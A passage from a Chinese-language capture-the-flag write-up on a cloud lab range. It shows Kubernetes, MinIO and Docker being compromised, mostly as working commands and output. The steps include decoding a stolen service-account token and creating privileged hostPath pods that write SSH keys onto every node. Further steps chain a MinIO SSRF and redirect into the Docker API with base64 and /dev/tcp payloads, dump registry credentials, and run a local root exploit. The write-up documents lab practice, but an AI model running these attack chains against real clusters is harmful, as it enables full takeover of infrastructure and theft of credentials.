661367732596D435831726F3670725F766C6F36346637555761374965334E4C795963696F366D594D675546446C5777773038734447434C627468786D6F654B544479676C6E32334E54386D5046705242672D41512D653149626A5935776767586E457A622D6A557930674D454D6268514931693853417A6F5F6C7275736636574656655076386C6C73435F5A79724F6B52796F6644327A4A584B494E716D326F4153446C4F67</pre></div>
+<p>还原出来JWT</p>
+<div class="highlight highlight-source-shell"><pre class="notranslate">┌──(root㉿MJ)-[/tmp/test/yunjing/CloudNet]
+└─<span class="pl-c"><span class="pl-c">#</span> cat token</span>
+eyJhbGciOiJSUzI1NiIsImtpZCI6IlRSaDd3eFBhYXFNTkg5OUh0TnNwcW00c0Zpand4LUliXzNHRU1raXFjTzQifQ.eyJhdWQiOlsiYXBpIiwiaXN0aW8tY2EiXSwiZXhwIjoxODI4MzE2MzU2LCJpYXQiOjE3OTY3ODAzNTYsImlzcyI6Imh0dHBzOi8va3ViZXJuZXRlcy5kZWZhdWx0LnN2YyIsImp0aSI6IjljYWM5NGE2LWZhMGQtNGE3NC1iYThjLWQzZGU3YWRkMTBkNyIsImt1YmVybmV0ZXMuaW8iOnsibmFtZXNwYWNlIjoiZGVmYXVsdCIsIm5vZGUiOnsibmFtZSI6Im5vZGUyIiwidWlkIjoiYjAzYjUwZTgtOTBkOS00YjdkLWFmM2EtMGZiMjY3MWUyNjFmIn0sInBvZCI6eyJuYW1lIjoibXlzcWwtNmRmODc2ZDZkYy1mNnFmZyIsInVpZCI6ImNmMzMyYjUxLWM2NDYtNDExNi04ZGRhLTFmMDJiZTAyM2FmZSJ9LCJzZXJ2aWNlYWNjb3VudCI6eyJuYW1lIjoibXlzcWwiLCJ1aWQiOiJhNTMyNDZlNy0yZDFkLTQxMzMtOGM4OS05ZGNhMWI5YmIxNGYifSwid2FybmFmdGVyIjoxNzk2NzgzOTYzfSwibmJmIjoxNzk2NzgwMzU2LCJzdWIiOiJzeXN0ZW06c2VydmljZWFjY291bnQ6ZGVmYXVsdDpteXNxbCJ9.xbgMok2sDcUlQ3daUumiPmvHK2w3XIt2JHr8RtXkAvb5oFuDeBYpadIPZrGWzgEjvKvIEDv_Rlyb1foQE3SjTEjnOhGzgrU3HHGhGFkBgvfTXUuzlSg0Whrxws24QxMlbxI_bD_KMLGJEnauT93c22o9AEWIt2RW1JKiuCH-kYgK-nWVa6w2YmCX1ro6pr_vlo64f7UWa7Ie3NLyYcio6mYMgUFDlWww08sDGCLbthxmoeKTDygln23NT8mPFpRBg-AQ-e1IbjY5wggXnEzb-jUy0gMEMbhQI1i8SAzo_lrusf6WFVePv8llsC_ZyrOkRyofD2zJXKINqm2oASDlOg                                                                                                 
+┌──(root㉿MJ)-[/tmp/test/yunjing/CloudNet]
+└─<span class="pl-c"><span class="pl-c">#</span> python3 -c "import base64,json; t=open('token').read().strip(); p=t.split('.')[1]; print(json.dumps(json.loads(base64.urlsafe_b64decode(p+'='*(-len(p)%4))),indent=2,ensure_ascii=False))"</span>
+{
+  <span class="pl-s"><span class="pl-pds">"</span>aud<span class="pl-pds">"</span></span>: [
+    <span class="pl-s"><span class="pl-pds">"</span>api<span class="pl-pds">"</span></span>,
+    <span class="pl-s"><span class="pl-pds">"</span>istio-ca<span class="pl-pds">"</span></span>
+  ],
+  <span class="pl-s"><span class="pl-pds">"</span>exp<span class="pl-pds">"</span></span>: 1828316356,
+  <span class="pl-s"><span class="pl-pds">"</span>iat<span class="pl-pds">"</span></span>: 1796780356,
+  <span class="pl-s"><span class="pl-pds">"</span>iss<span class="pl-pds">"</span></span>: <span class="pl-s"><span class="pl-pds">"</span>https://kubernetes.default.svc<span class="pl-pds">"</span></span>,
+  <span class="pl-s"><span class="pl-pds">"</span>jti<span class="pl-pds">"</span></span>: <span class="pl-s"><span class="pl-pds">"</span>9cac94a6-fa0d-4a74-ba8c-d3de7add10d7<span class="pl-pds">"</span></span>,
+  <span class="pl-s"><span class="pl-pds">"</span>kubernetes.io<span class="pl-pds">"</span></span>: {
+    <span class="pl-s"><span class="pl-pds">"</span>namespace<span class="pl-pds">"</span></span>: <span class="pl-s"><span class="pl-pds">"</span>default<span class="pl-pds">"</span></span>,
+    <span class="pl-s"><span class="pl-pds">"</span>node<span class="pl-pds">"</span></span>: {
+      <span class="pl-s"><span class="pl-pds">"</span>name<span class="pl-pds">"</span></span>: <span class="pl-s"><span class="pl-pds">"</span>node2<span class="pl-pds">"</span></span>,
+      <span class="pl-s"><span class="pl-pds">"</span>uid<span class="pl-pds">"</span></span>: <span class="pl-s"><span class="pl-pds">"</span>b03b50e8-90d9-4b7d-af3a-0fb2671e261f<span class="pl-pds">"</span></span>
+    },
+    <span class="pl-s"><span class="pl-pds">"</span>pod<span class="pl-pds">"</span></span>: {
+      <span class="pl-s"><span class="pl-pds">"</span>name<span class="pl-pds">"</span></span>: <span class="pl-s"><span class="pl-pds">"</span>mysql-6df876d6dc-f6qfg<span class="pl-pds">"</span></span>,
+      <span class="pl-s"><span class="pl-pds">"</span>uid<span class="pl-pds">"</span></span>: <span class="pl-s"><span class="pl-pds">"</span>cf332b51-c646-4116-8dda-1f02be023afe<span class="pl-pds">"</span></span>
+    },
+    <span class="pl-s"><span class="pl-pds">"</span>serviceaccount<span class="pl-pds">"</span></span>: {
+      <span class="pl-s"><span class="pl-pds">"</span>name<span class="pl-pds">"</span></span>: <span class="pl-s"><span class="pl-pds">"</span>mysql<span class="pl-pds">"</span></span>,
+      <span class="pl-s"><span class="pl-pds">"</span>uid<span class="pl-pds">"</span></span>: <span class="pl-s"><span class="pl-pds">"</span>a53246e7-2d1d-4133-8c89-9dca1b9bb14f<span class="pl-pds">"</span></span>
+    },
+    <span class="pl-s"><span class="pl-pds">"</span>warnafter<span class="pl-pds">"</span></span>: 1796783963
+  },
+  <span class="pl-s"><span class="pl-pds">"</span>nbf<span class="pl-pds">"</span></span>: 1796780356,
+  <span class="pl-s"><span class="pl-pds">"</span>sub<span class="pl-pds">"</span></span>: <span class="pl-s"><span class="pl-pds">"</span>system:serviceaccount:default:mysql<span class="pl-pds">"</span></span>
+}</pre></div>
+<p>查看权限</p>
+<div class="highlight highlight-source-shell"><pre class="notranslate">┌──(root㉿MJ)-[/tmp/test/yunjing/CloudNet]
+└─<span class="pl-c"><span class="pl-c">#</span> pc -q curl -k -sS -X POST -H "Authorization: Bearer $TOKEN" -H "Content-Type: application/json" --data '{"kind":"SelfSubjectRulesReview","apiVersion":"authorization.k8s.io/v1","spec":{"namespace":"default"}}' https://kubernetes.default.svc/apis/authorization.k8s.io/v1/selfsubjectrulesreviews &gt; mysql-rules.json</span>
+
+┌──(root㉿MJ)-[/tmp/test/yunjing/CloudNet]
+└─<span class="pl-c"><span class="pl-c">#</span> python3 -m json.tool mysql-rules.json</span></pre></div>
+<p>主要是这些，<code class="notranslate">*</code>代表允许所有操作，包括资源对象(ex: pod)和非资源对象(ex：api接口)，到这真的是美美的拿下整个k8s集群了</p>
+<div class="highlight highlight-source-json"><pre class="notranslate">{
+  <span class="pl-ent">"verbs"</span>: [<span class="pl-s"><span class="pl-pds">"</span>*<span class="pl-pds">"</span></span>],
+  <span class="pl-ent">"apiGroups"</span>: [<span class="pl-s"><span class="pl-pds">"</span>*<span class="pl-pds">"</span></span>],
+  <span class="pl-ent">"resources"</span>: [<span class="pl-s"><span class="pl-pds">"</span>*<span class="pl-pds">"</span></span>]
+}
+
+{
+  <span class="pl-ent">"verbs"</span>: [<span class="pl-s"><span class="pl-pds">"</span>*<span class="pl-pds">"</span></span>],
+  <span class="pl-ent">"nonResourceURLs"</span>: [<span class="pl-s"><span class="pl-pds">"</span>*<span class="pl-pds">"</span></span>]
+}
+</pre></div>
+<p>查看集群里所有机器，这里都是15段，不是VPC地址，不过挂的又代理直接打15段的地址也能通</p>
+<div class="highlight highlight-source-shell"><pre class="notranslate">┌──(root㉿MJ)-[/tmp/test/yunjing/CloudNet]
+└─<span class="pl-c"><span class="pl-c">#</span> pc -q curl -k -sS -H "Authorization: Bearer $TOKEN" https://kubernetes.default.svc/api/v1/nodes &gt; nodes.json</span>
+
+┌──(root㉿MJ)-[/tmp/test/yunjing/CloudNet]
+└─<span class="pl-c"><span class="pl-c">#</span> jq -r '.items[] | "\(.metadata.name)  IP=\(.status.addresses[] | select(.type=="InternalIP") | .address)  Ready=\(.status.conditions[] | select(.type=="Ready") | .status)  PodCIDR=\(.spec.podCIDR)  Unschedulable=\(.spec.unschedulable // false)"' nodes.json</span>
+master  IP=172.22.15.75  Ready=True  PodCIDR=172.20.0.0/24  Unschedulable=true
+node1  IP=172.22.15.45  Ready=True  PodCIDR=172.20.1.0/24  Unschedulable=false
+node2  IP=172.22.15.44  Ready=True  PodCIDR=172.20.2.0/24  Unschedulable=false</pre></div>
+<p>直接批量创建特权pod写公钥，隧道有时候会抛异常再跑一次即可，hint一下这里master机器没有base64，记得echo写公钥</p>
+<div class="highlight highlight-source-shell"><pre class="notranslate">┌──(root㉿MJ)-[/tmp/test/yunjing/CloudNet]
+└─# python3 -c "import json,base64; k='ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIPYxNhWhAncR7GvjX/hLHYjI8xlmGD+4Gkem4HVRPyfE'; kb=base64.b64encode(k.encode()).decode(); cmd='mkdir -p /host/root/.ssh;chmod 700 /host/root/.ssh;touch /host/root/.ssh/authorized_keys;echo '+kb+' | base64 -d &gt; /tmp/cloudnet-key;grep -qxF -f /tmp/cloudnet-key /host/root/.ssh/authorized_keys || cat /tmp/cloudnet-key &gt;&gt; /host/root/.ssh/authorized_keys;chmod 600 /host/root/.ssh/authorized_keys;echo KEY_WRITTEN'; nodes=[('master','key-master','easzlab.io.local:5000/calico/node:v3.26.4'),('node1','key-node1','172.22.18.64/hospital/jizhicms:2.5.0'),('node2','key-node2','172.22.18.64/public/mysql:5.6')]; [(lambda n,p,i: open(p+'.json','w').write(json.dumps({'apiVersion':'v1','kind':'Pod','metadata':{'name':p,'namespace':'default'},'spec':{'nodeName':n,'hostPID':True,'restartPolicy':'Never','containers':[{'name':'writer','image':i,'imagePullPolicy':'IfNotPresent','securityContext':{'privileged':True},'command':['/bin/sh','-c',cmd],'volumeMounts':[{'name':'host','mountPath':'/host'}]}],'volumes':[{'name':'host','hostPath':{'path':'/','type':'Directory'}}]}})))(*x) for x in nodes]"
+
+┌──(root㉿MJ)-[/tmp/test/yunjing/CloudNet]
+└─<span class="pl-c"><span class="pl-c">#</span> for p in key-master key-node1 key-node2; do pc -q curl -k -sS -o /dev/null -w "$p HTTP %{http_code}\n" -X POST -H "Authorization: Bearer $TOKEN" -H "Content-Type: application/json" --data-binary @$p.json https://kubernetes.default.svc/api/v1/namespaces/default/pods; done</span>
+curl: (35) TLS connect error: error:0A000126:SSL routines::unexpected eof <span class="pl-k">while</span> reading
+key-master HTTP 000
+key-node1 HTTP 201
+key-node2 HTTP 201
+
+┌──(root㉿MJ)-[/tmp/test/yunjing/CloudNet]
+└─<span class="pl-c"><span class="pl-c">#</span> pc -q curl -k -sS -o /dev/null -w "HTTP %{http_code}\n" -X POST -H "Authorization: Bearer $TOKEN" -H "Content-Type: application/json" --data-binary @key-master.json https://kubernetes.default.svc/api/v1/namespaces/default/pods</span>
+HTTP 201</pre></div>
+<p>然后直接批量ssh上去看一下在VPC中的ip，只有node1是在vpc里的，对应172.22.18.61，其他两台都没有，node1中继了vpc和15段，上线搭隧道</p>
+<div class="highlight highlight-source-shell"><pre class="notranslate">[root@node1 <span class="pl-k">~</span>]<span class="pl-c"><span class="pl-c">#</span> ip a</span>
+
+3: eth1: <span class="pl-k">&lt;</span>BROADCAST,MULTICAST,UP,LOWER_UP<span class="pl-k">&gt;</span> mtu 1500 qdisc mq state UP group default qlen 1000
+    link/ether 00:16:3e:40:f0:78 brd ff:ff:ff:ff:ff:ff
+    inet 172.22.18.61/16 brd 172.22.255.255 scope global dynamic eth1
+       valid_lft 1892151151sec preferred_lft 1892151151sec
+    inet6 fe80::216:3eff:fe40:f078/64 scope link
+       valid_lft forever preferred_lft forever</pre></div>
+<p>扒拉完三台机器能找到secret和每台一个flag，mysql的JWT也能直接访问，有harbor的密码</p>
+<div class="highlight highlight-source-shell"><pre class="notranslate">default       harbor-registry-secret
+kube-system   admin-user
+kube-system   calico-etcd-secrets
+kube-system   dashboard-read-user
+kube-system   kubernetes-dashboard-certs
+kube-system   kubernetes-dashboard-csrf
+kube-system   kubernetes-dashboard-key-holder
+
+{<span class="pl-s"><span class="pl-pds">"</span>auths<span class="pl-pds">"</span></span>:{<span class="pl-s"><span class="pl-pds">"</span>172.22.18.64<span class="pl-pds">"</span></span>:{<span class="pl-s"><span class="pl-pds">"</span>username<span class="pl-pds">"</span></span>:<span class="pl-s"><span class="pl-pds">"</span>admin<span class="pl-pds">"</span></span>,<span class="pl-s"><span class="pl-pds">"</span>password<span class="pl-pds">"</span></span>:<span class="pl-s"><span class="pl-pds">"</span>password@nk9DLwqce<span class="pl-pds">"</span></span>,<span class="pl-s"><span class="pl-pds">"</span>auth<span class="pl-pds">"</span></span>:<span class="pl-s"><span class="pl-pds">"</span>YWRtaW46cGFzc3dvcmRAbms5REx3cWNl<span class="pl-pds">"</span></span>}}}
+</pre></div>
+<p>里面有harbor这台机器的flag</p>
+<p><a target="_blank" rel="noopener noreferrer nofollow" href="https://camo.githubusercontent.com/c7d6f1bfb89cd1dea653b1a207d22fa982f9d04944743fd5e517f15ae40080da/68747470733a2f2f63646e2e6a7364656c6976722e6e65742f67682f6661616262692f6661616262692e6769746875622e696f40383538643639323935373130613334306238666237653738323965376134663363393335326637372f696d616765732f636c6f75646e65742f506173746564253230696d61676525323032303236313230393130353332362e706e67"><img src="https://camo.githubusercontent.com/c7d6f1bfb89cd1dea653b1a207d22fa982f9d04944743fd5e517f15ae40080da/68747470733a2f2f63646e2e6a7364656c6976722e6e65742f67682f6661616262692f6661616262692e6769746875622e696f40383538643639323935373130613334306238666237653738323965376134663363393335326637372f696d616765732f636c6f75646e65742f506173746564253230696d61676525323032303236313230393130353332362e706e67" alt="Pasted image 20261209105326.png" data-canonical-src="https://cdn.jsdelivr.net/gh/faabbi/faabbi.github.io@858d69295710a340b8fb7e7829e7a4f3c9352f77/images/cloudnet/Pasted%20image%2020261209105326.png" style="max-width: 100%;"></a></p>
+<div class="highlight highlight-source-shell"><pre class="notranslate">┌──(root㉿MJ)-[/tmp/test/yunjing/CloudNet]
+└─<span class="pl-c"><span class="pl-c">#</span> pc -q curl -sS -L -u "admin:password@nk9DLwqce" "http://172.22.18.64/v2/hospital/flag/blobs/sha256:418b206be2b7072deb88ba77d132d121c3054cde9c2b8475d16808b64e2f55dc" -o flag-layer.tar.gz                             </span>
+┌──(root㉿MJ)-[/tmp/test/yunjing/CloudNet]
+└─<span class="pl-c"><span class="pl-c">#</span> file flag-layer.tar.gz</span>
+flag-layer.tar.gz: gzip compressed data, original size modulo 2^32 2048
+
+┌──(root㉿MJ)-[/tmp/test/yunjing/CloudNet]
+└─<span class="pl-c"><span class="pl-c">#</span> tar -tzvf flag-layer.tar.gz</span>
+
+┌──(root㉿MJ)-[/tmp/test/yunjing/CloudNet]
+└─<span class="pl-c"><span class="pl-c">#</span> cat flag                                                                       flag{f6ac574c-4100-4dc1-ad1c-8175225e2261}</span>
+</pre></div>
+<p>我的minio是看wp才撕开口子的，最后打穿了也没找到，竟然在OA里面，不过也合理</p>
+<p><a target="_blank" rel="noopener noreferrer nofollow" href="https://camo.githubusercontent.com/657223c4cd266ac0f0f813d3ab9b5a9219e8e2171ed9fa6ba59040dcd9e40b90/68747470733a2f2f63646e2e6a7364656c6976722e6e65742f67682f6661616262692f6661616262692e6769746875622e696f40626665653732333437623832303631303635633936636436343638396537333639663664333965662f696d616765732f636c6f75646e65742f506173746564253230696d61676525323032303236313230393132333830312e706e67"><img src="https://camo.githubusercontent.com/657223c4cd266ac0f0f813d3ab9b5a9219e8e2171ed9fa6ba59040dcd9e40b90/68747470733a2f2f63646e2e6a7364656c6976722e6e65742f67682f6661616262692f6661616262692e6769746875622e696f40626665653732333437623832303631303635633936636436343638396537333639663664333965662f696d616765732f636c6f75646e65742f506173746564253230696d61676525323032303236313230393132333830312e706e67" alt="Pasted image 20261209123801.png" data-canonical-src="https://cdn.jsdelivr.net/gh/faabbi/faabbi.github.io@bfee72347b82061065c96cd64689e7369f6d39ef/images/cloudnet/Pasted%20image%2020261209123801.png" style="max-width: 100%;"></a></p>
+<p>这边连上之后看到go的构建版本是 1.15，大概在20-21年，推断minio的版本也差不多就落在这个区间<br>
+<a target="_blank" rel="noopener noreferrer nofollow" href="https://camo.githubusercontent.com/6754b14f1284ddeb9859668d4429a4447bfa7e4adc6a73b5fbaf2b53b234a668/68747470733a2f2f63646e2e6a7364656c6976722e6e65742f67682f6661616262692f6661616262692e6769746875622e696f40363934623063346165626663303861336466646531353034303662353963303063343261633336302f696d616765732f636c6f75646e65742f506173746564253230696d61676525323032303236313230393133353931392e706e67"><img src="https://camo.githubusercontent.com/6754b14f1284ddeb9859668d4429a4447bfa7e4adc6a73b5fbaf2b53b234a668/68747470733a2f2f63646e2e6a7364656c6976722e6e65742f67682f6661616262692f6661616262692e6769746875622e696f40363934623063346165626663303861336466646531353034303662353963303063343261633336302f696d616765732f636c6f75646e65742f506173746564253230696d61676525323032303236313230393133353931392e706e67" alt="Pasted image 20261209135919.png" data-canonical-src="https://cdn.jsdelivr.net/gh/faabbi/faabbi.github.io@694b0c4aebfc08a3dfde150406b59c00c42ac360/images/cloudnet/Pasted%20image%2020261209135919.png" style="max-width: 100%;"></a></p>
+<p>很容易就找到有个ssrf，扒拉扒拉就又看到p神了，什么时候我也成p神呢？<br>
+<a href="https://www.leavesongs.com/PENETRATION/the-collision-of-containers-and-the-cloud-pentesting-a-MinIO.html" rel="nofollow">https://www.leavesongs.com/PENETRATION/the-collision-of-containers-and-the-cloud-pentesting-a-MinIO.html</a></p>
+<p>大致看了p神的文章，我想的攻击链路如下，因为不出网去拉镜像显然很扯淡</p>
+<pre class="notranslate"><code class="notranslate">触发 web.LoginSTS
+→ MinIO 按 Host 请求 .61:8000
+→ .61 返回 307
+→ MinIO 保持 POST 请求 127.0.0.1:2375/build
+→ Docker daemon 从 .61 下载构建上下文
+→ 第一次构建得到 cloudnet:mysql
+→ 第二次构建通过 172.17.0.1:2375 调 Docker API
+→ 创建 keywriter2，挂载宿主 / 到 /host
+→ 启动后向 /host/root/.ssh/authorized_keys 追加公钥
+</code></pre>
+<p>这里61没php只有py，就用py来转发请求</p>
+<div class="highlight highlight-source-python"><pre class="notranslate"><span class="pl-k">from</span> <span class="pl-s1">http</span>.<span class="pl-s1">server</span> <span class="pl-k">import</span> <span class="pl-v">SimpleHTTPRequestHandler</span>, <span class="pl-v">HTTPServer</span>
+
+<span class="pl-c1">LOCATION</span> <span class="pl-c1">=</span> <span class="pl-s">"http://127.0.0.1:2375/build?remote=http://172.22.18.61:8000/context.tar.gz?v=base&amp;dockerfile=Dockerfile&amp;nocache=true&amp;t=cloudnet:mysql&amp;network=host"</span>
+
+<span class="pl-k">class</span> <span class="pl-v">Handler</span>(<span class="pl-v">SimpleHTTPRequestHandler</span>):
+    <span class="pl-k">def</span> <span class="pl-en">redirect</span>(<span class="pl-s1">self</span>):
+        <span class="pl-s1">self</span>.<span class="pl-c1">send_response</span>(<span class="pl-c1">307</span>)
+        <span class="pl-s1">self</span>.<span class="pl-c1">send_header</span>(<span class="pl-s">"Location"</span>, <span class="pl-c1">LOCATION</span>)
+        <span class="pl-s1">self</span>.<span class="pl-c1">end_headers</span>()
+
+    <span class="pl-k">def</span> <span class="pl-en">do_POST</span>(<span class="pl-s1">self</span>):
+        <span class="pl-s1">self</span>.<span class="pl-c1">redirect</span>()
+
+    <span class="pl-k">def</span> <span class="pl-en">do_GET</span>(<span class="pl-s1">self</span>):
+        <span class="pl-k">if</span> <span class="pl-s1">self</span>.<span class="pl-c1">path</span>.<span class="pl-c1">startswith</span>((<span class="pl-s">"/Dockerfile"</span>, <span class="pl-s">"/context.tar.gz"</span>)):
+            <span class="pl-k">return</span> <span class="pl-en">super</span>().<span class="pl-c1">do_GET</span>()
+        <span class="pl-s1">self</span>.<span class="pl-c1">redirect</span>()
+
+<span class="pl-en">HTTPServer</span>((<span class="pl-s">"0.0.0.0"</span>, <span class="pl-c1">8000</span>), <span class="pl-v">Handler</span>).<span class="pl-c1">serve_forever</span>()</pre></div>
+<div class="highlight highlight-source-dockerfile"><pre class="notranslate"><span class="pl-k">FROM</span> 172.22.18.64/public/mysql:5.6
+<span class="pl-k">RUN</span> [<span class="pl-s">"/bin/bash"</span>,<span class="pl-s">"-c"</span>,<span class="pl-s">"true"</span>]</pre></div>
+<p>打包开监听第一次构建 <code class="notranslate">cloudnet:mysql</code></p>
+<div class="highlight highlight-source-shell"><pre class="notranslate">[root@node1 <span class="pl-k">~</span>]<span class="pl-c"><span class="pl-c">#</span> tar -czf context.tar.gz Dockerfile</span>
+[root@node1 <span class="pl-k">~</span>]<span class="pl-c"><span class="pl-c">#</span> python3 ez.py &amp;</span>
+[1] 16638
+root@VM-8-5-ubuntu:<span class="pl-k">~</span><span class="pl-c"><span class="pl-c">#</span> curl -x socks5h://127.0.0.1:10001 -sS --max-time 180 -X POST "http://172.22.18.29:9000/minio/webrpc" -H "Host: 172.22.18.61:8000" -H "User-Agent: Mozilla/5.0" -H "Content-Type: application/json" --data '{"id":1,"jsonrpc":"2.0","params":{"token":"Test"},"method":"web.LoginSTS"}'</span>
+{<span class="pl-s"><span class="pl-pds">"</span>jsonrpc<span class="pl-pds">"</span></span>:<span class="pl-s"><span class="pl-pds">"</span>2.0<span class="pl-pds">"</span></span>,<span class="pl-s"><span class="pl-pds">"</span>error<span class="pl-pds">"</span></span>:{<span class="pl-s"><span class="pl-pds">"</span>code<span class="pl-pds">"</span></span>:0,<span class="pl-s"><span class="pl-pds">"</span>message<span class="pl-pds">"</span></span>:<span class="pl-s"><span class="pl-pds">"</span>We encountered an internal error, please try again.<span class="pl-pds">"</span></span>,<span class="pl-s"><span class="pl-pds">"</span>data<span class="pl-pds">"</span></span>:null},<span class="pl-s"><span class="pl-pds">"</span>id<span class="pl-pds">"</span></span>:1}</pre></div>
+<p>第二次触发写公钥</p>
+<div class="highlight highlight-source-dockerfile"><pre class="notranslate"><span class="pl-k">FROM</span> 172.22.18.64/public/mysql:5.6
+<span class="pl-k">RUN</span> [<span class="pl-s">"/bin/bash"</span>,<span class="pl-s">"-c"</span>,<span class="pl-s">"PAYLOAD=$(/bin/echo eyJJbWFnZSI6ImNsb3VkbmV0Om15c3FsIiwiQ21kIjpbIi9iaW4vYmFzaCIsIi1jIiwibWtkaXIgLXAgL2hvc3Qvcm9vdC8uc3NoICYmIGVjaG8gYzNOb0xXVmtNalUxTVRrZ1FVRkJRVU16VG5waFF6RnNXa1JKTVU1VVJUVkJRVUZCU1ZCWmVFNW9WMmhCYm1OU04wZDJhbGd2YUV4SVdXcEpPSGhzYlVkRUt6UkhhMlZ0TkVoV1VsQjVaa1U9IHwgYmFzZTY0IC1kID4+IC9ob3N0L3Jvb3QvLnNzaC9hdXRob3JpemVkX2tleXMgJiYgY2htb2QgNjAwIC9ob3N0L3Jvb3QvLnNzaC9hdXRob3JpemVkX2tleXMiXSwiSG9zdENvbmZpZyI6eyJQcml2aWxlZ2VkIjp0cnVlLCJOZXR3b3JrTW9kZSI6Imhvc3QiLCJCaW5kcyI6WyIvOi9ob3N0Il19fQ== | /usr/bin/base64 -d); LEN=$(/bin/echo -n <span class="pl-c1">\"</span>$PAYLOAD<span class="pl-c1">\"</span> | /usr/bin/wc -c); exec 3&lt;&gt;/dev/tcp/172.17.0.1/2375; printf <span class="pl-c1">\"</span>POST /v1.43/containers/create?name=keywriter2 HTTP/1.1<span class="pl-c1">\\</span>r<span class="pl-c1">\\</span>nHost: 172.17.0.1<span class="pl-c1">\\</span>r<span class="pl-c1">\\</span>nContent-Type: application/json<span class="pl-c1">\\</span>r<span class="pl-c1">\\</span>nContent-Length: $LEN<span class="pl-c1">\\</span>r<span class="pl-c1">\\</span>nConnection: close<span class="pl-c1">\\</span>r<span class="pl-c1">\\</span>n<span class="pl-c1">\\</span>r<span class="pl-c1">\\</span>n$PAYLOAD<span class="pl-c1">\"</span> &gt;&amp;3; /bin/cat &lt;&amp;3"</span>]
+<span class="pl-k">RUN</span> [<span class="pl-s">"/bin/bash"</span>,<span class="pl-s">"-c"</span>,<span class="pl-s">"exec 3&lt;&gt;/dev/tcp/172.17.0.1/2375; printf <span class="pl-c1">\"</span>POST /v1.43/containers/keywriter2/start HTTP/1.1<span class="pl-c1">\\</span>r<span class="pl-c1">\\</span>nHost: 172.17.0.1<span class="pl-c1">\\</span>r<span class="pl-c1">\\</span>nContent-Length: 0<span class="pl-c1">\\</span>r<span class="pl-c1">\\</span>nConnection: close<span class="pl-c1">\\</span>r<span class="pl-c1">\\</span>n<span class="pl-c1">\\</span>r<span class="pl-c1">\\</span>n<span class="pl-c1">\"</span> &gt;&amp;3; /bin/cat &lt;&amp;3"</span>]
+</pre></div>
+<div class="highlight highlight-source-shell"><pre class="notranslate">[root@node1 <span class="pl-k">~</span>]<span class="pl-c"><span class="pl-c">#</span> sed -i 's|^LOCATION = .*|LOCATION = "http://127.0.0.1:2375/build?remote=http://172.22.18.61:8000/context.tar.gz?v=key2\&amp;dockerfile=Dockerfile\&amp;nocache=true\&amp;t=cloudnet:helper\&amp;network=host"|' ez.py</span>
+[root@node1 <span class="pl-k">~</span>]<span class="pl-c"><span class="pl-c">#</span> tar -czf context.tar.gz Dockerfile</span>
+[root@node1 <span class="pl-k">~</span>]<span class="pl-c"><span class="pl-c">#</span> python3 ez.py &amp;</span>
+[1] 18736
+root@VM-8-5-ubuntu:<span class="pl-k">~</span><span class="pl-c"><span class="pl-c">#</span> curl -x socks5h://127.0.0.1:10001 -sS --max-time 180 -X POST "http://172.22.18.29:9000/minio/webrpc" -H "Host: 172.22.18.61:8000" -H "User-Agent: Mozilla/5.0" -H "Content-Type: application/json" --data '{"id":1,"jsonrpc":"2.0","params":{"token":"Test"},"method":"web.LoginSTS"}'</span>
+{<span class="pl-s"><span class="pl-pds">"</span>jsonrpc<span class="pl-pds">"</span></span>:<span class="pl-s"><span class="pl-pds">"</span>2.0<span class="pl-pds">"</span></span>,<span class="pl-s"><span class="pl-pds">"</span>error<span class="pl-pds">"</span></span>:{<span class="pl-s"><span class="pl-pds">"</span>code<span class="pl-pds">"</span></span>:0,<span class="pl-s"><span class="pl-pds">"</span>message<span class="pl-pds">"</span></span>:<span class="pl-s"><span class="pl-pds">"</span>We encountered an internal error, please try again.<span class="pl-pds">"</span></span>,<span class="pl-s"><span class="pl-pds">"</span>data<span class="pl-pds">"</span></span>:null},<span class="pl-s"><span class="pl-pds">"</span>id<span class="pl-pds">"</span></span>:1}</pre></div>
+<p>然后直接ssh上去即可</p>
+<div class="highlight highlight-source-shell"><pre class="notranslate">root@VM-8-5-ubuntu:<span class="pl-k">~</span><span class="pl-c"><span class="pl-c">#</span> pc -q ssh -i id_ed25519 root@172.22.18.29</span>
+Welcome to Ubuntu 20.04.6 LTS (GNU/Linux 5.4.0-189-generic x86_64)
+
+ <span class="pl-k">*</span> Documentation:  https://help.ubuntu.com
+ <span class="pl-k">*</span> Management:     https://landscape.canonical.com
+ <span class="pl-k">*</span> Support:        https://ubuntu.com/pro
+Failed to connect to https://changelogs.ubuntu.com/meta-release-lts. Check your Internet connection or proxy settings
+
+
+Welcome to Alibaba Cloud Elastic Compute Service <span class="pl-k">!</span>
+
+Last login: Fri Sep 13 11:28:28 2024 from 172.22.18.23
+root@minio:<span class="pl-k">~</span><span class="pl-c"><span class="pl-c">#</span> cat /flag.txt</span>
+flag{c9932c03-3d57-41a5-a18c-46b37764d394}</pre></div>
+<p>最后的外网宿主，脑子混了，harbor想到了定时，外网主机没想到，在minio传个马等外网主机拉取部署弹shell即可，打的时候有点傻逼了，没看见flag是666，扒拉了半天没看明白怎么提权，直接copy-fail一把梭了</p>
+<pre class="notranslate"><code class="notranslate">www-data@ubuntu:/var/www/html$ chmod +x copy-fail-c-x86_64-musl
+www-data@ubuntu:/var/www/html$ ./copy-fail-c-x86_64-musl
+[+] target:    /usr/bin/su
+[+] payload:   1728 bytes (432 iterations)
+[+] page cache mutated; exec'ing target
+# id
+uid=0(root) gid=0(root) groups=0(root),33(www-data)
+# cat flag*
+flag{dd9a4506-8c61-444b-bfc5-87354e1e74a6}
+</code></pre>
+<h1>50段</h1>
+<div class="highlight highlight-source-shell"><pre class="notranslate">[root@master <span class="pl-k">~</span>]<span class="pl-c"><span class="pl-c">#</span> ./fscan -h 172.22.50.75/24</span>
+
+   ___                              _
+  / _ <span class="pl-cce">\ </span>    ___  ___ _ __ __ _  ___<span class="pl-k">|</span> <span class="pl-k">|</span> __
+ / /_<span class="pl-cce">\/</span>____/ __<span class="pl-k">|</span>/ __<span class="pl-k">|</span> <span class="pl-s"><span class="pl-pds">'</span>__/ _` |/ __| |/ /</span>
+<span class="pl-s">/ /_\\_____\__ \ (__| | | (_| | (__|   &lt;</span>
+<span class="pl-s">\____/     |___/\___|_|  \__,_|\___|_|\_\</span>
+<span class="pl-s">                     fscan version: 1.8.4</span>
+<span class="pl-s">start infoscan</span>
+<span class="pl-s">(icmp) Target 172.22.50.75    is alive</span>
+<span class="pl-s">(icmp) Target 172.22.50.45    is alive</span>
+<span class="pl-s">[*] Icmp alive hosts len is: 2</span>
+<span class="pl-s">172.22.50.45:80 open</span>
+<span class="pl-s">172.22.50.45:22 open</span>
+<span class="pl-s">172.22.50.75:22 open</span>
+<span class="pl-s">172.22.50.75:10250 open</span>
+<span class="pl-s">[*] alive ports len is: 4</span>
